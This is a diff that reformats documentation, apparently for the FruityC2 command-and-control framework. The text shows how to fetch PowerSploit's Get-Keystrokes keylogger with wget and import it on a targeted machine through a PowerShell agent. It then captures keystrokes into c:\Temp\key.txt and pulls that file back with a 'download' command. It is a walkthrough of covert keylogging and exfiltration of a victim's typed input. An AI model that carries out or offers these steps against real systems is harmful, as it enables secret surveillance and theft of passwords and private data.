@@ -5,10 +5,10 @@ https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Exfiltratio
 
 But of course, these steps will apply for any PowerShell script or module. You just need import the module in the context of the targeted machine, read the documentation of the module/script, and use it in the same way than a normal shell.
 
-Note: For now, this can only be used with PowerShell agents, and it will not work with the Python and .NET agents.
+**Note**: For now, this can only be used with PowerShell agents, and it will not work with the Python and .NET agents.
 
 Adding the module/script is very simple, just put the file inside <FruityC2>/modules folder.
-root@FruityC2:/root/FruityC2/modules# wget https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Exfiltration/Get-Keystrokes.ps1
+`root@FruityC2:/root/FruityC2/modules# wget https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Exfiltration/Get-Keystrokes.ps1`
 
 Then we can access the available modules, and we will see that the file is there for being used. Remember that first we need to click on a target.
 
@@ -30,8 +30,8 @@ Simple test, open notepad (or whatever you want) on the target and write somethi
 
 To get the file containing the keystrokes, go to the folder where the file is located and write the command “download” followed by the name of the file.
 
-cd c:\Temp
-download key.txt
+`cd c:\Temp`
+`download key.txt`
 
 <img src="https://imgur.com/KMOMV5W.png" w-idth="760">
 
